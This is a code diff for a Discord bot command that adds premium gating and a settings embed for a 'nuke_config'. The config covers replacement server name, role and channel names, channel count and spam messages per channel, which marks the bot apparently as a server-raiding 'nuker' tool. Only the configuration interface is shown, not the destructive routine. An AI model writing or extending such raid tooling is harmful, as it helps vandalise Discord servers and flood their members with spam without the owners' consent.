         await interaction.followup.send(embed=embed, ephemeral=True)
 
     async def on_error(self, interaction, error):
-        await interaction.followup.send("❌ Something broke.", ephemeral=True)
+        try: await interaction.followup.send("❌ Something broke.", ephemeral=True)
+        except Exception: pass
 
 @bot.command(name="LHP")
 async def lhp(ctx):
     try: await ctx.message.delete()
     except Exception: pass
+    if not is_premium(ctx.author.id):
+        await ctx.send("❌ Premium required.", delete_after=5); return
     class LHPView(discord.ui.View):
         def __init__(self): super().__init__(timeout=60)
         @discord.ui.button(label="⚙️ Open Config Editor", style=discord.ButtonStyle.blurple)
         async def open_modal(self, interaction, button):
-            if interaction.user.id != ctx.author.id: await interaction.response.send_message("❌ Not for you.", ephemeral=True); return
-            await interaction.response.send_modal(LHPModal()); self.stop()
-    msg = await ctx.send(embed=discord.Embed(title="⚙️ LH Premium Config", description="Click to open.\nRequires a valid token.", color=0xffd700), view=LHPView())
+            if interaction.user.id != ctx.author.id:
+                await interaction.response.send_message("❌ Not for you.", ephemeral=True); return
+            await interaction.response.send_modal(LHPModal1()); self.stop()
+    cfg = nuke_config
+    embed = discord.Embed(title="⚙️ LH Premium Config", color=0xffd700, timestamp=discord.utils.utcnow())
+    embed.add_field(name="Current Settings", value=(
+        f"Server Name: `{cfg['server_name']}`\n"
+        f"Server Desc: `{cfg['server_desc'] or '(none)'}`\n"
+        f"Role Name: `{cfg['role_name']}`\n"
+        f"Channel Name: `{cfg['channel_name']}`\n"
+        f"Channels: `{cfg['channel_count']}` | Spam/ch: `{cfg['spam_count']}`\n"
+        f"Icon loaded: `{'yes' if cfg.get('server_icon') else 'no'}`"
+    ), inline=False)
+    embed.set_footer(text="Premium — click to edit")
+    msg = await ctx.send(embed=embed, view=LHPView())
     await asyncio.sleep(61)
     try: await msg.delete()
     except Exception: pass
